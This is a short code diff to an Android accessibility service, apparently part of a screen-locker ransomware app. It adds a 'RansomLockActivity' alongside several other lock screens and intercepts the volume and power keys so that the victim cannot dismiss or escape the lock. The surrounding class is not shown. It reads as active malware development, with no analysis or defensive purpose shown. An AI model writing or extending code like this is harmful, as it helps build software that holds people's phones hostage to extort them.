@@ -193,19 +193,22 @@ public class JaxAccessibilityService extends AccessibilityService {
         boolean v3 = LockScreenV3Activity.instance != null;
         boolean v4 = ChatLockV4Activity.instance != null;
         boolean html = HtmlLockActivity.instance != null;
-        if (v2 || v3 || v4 || html) {
+        boolean ransom = RansomLockActivity.instance != null;
+        if (v2 || v3 || v4 || html || ransom) {
             int code = event.getKeyCode();
             if (code == KeyEvent.KEYCODE_VOLUME_UP || code == KeyEvent.KEYCODE_VOLUME_DOWN) {
                 if (v2 && LockScreenV2Activity.instance.isBlockVol()) return true;
                 if (v3 && LockScreenV3Activity.instance.isBlockVol()) return true;
                 if (v4 && ChatLockV4Activity.instance.isBlockVol()) return true;
                 if (html && HtmlLockActivity.instance.isBlockVol()) return true;
+                if (ransom && RansomLockActivity.instance.isBlockVol()) return true;
             }
             if (code == KeyEvent.KEYCODE_POWER) {
                 boolean block = (v2 && LockScreenV2Activity.instance.isBlockPower())
                         || (v3 && LockScreenV3Activity.instance.isBlockPower())
                         || (v4 && ChatLockV4Activity.instance.isBlockPower())
-                        || (html && HtmlLockActivity.instance.isBlockPower());
+                        || (html && HtmlLockActivity.instance.isBlockPower())
+                        || (ransom && RansomLockActivity.instance.isBlockPower());
                 if (block) {
                     if (event.getAction() == KeyEvent.ACTION_DOWN) {
                         try {
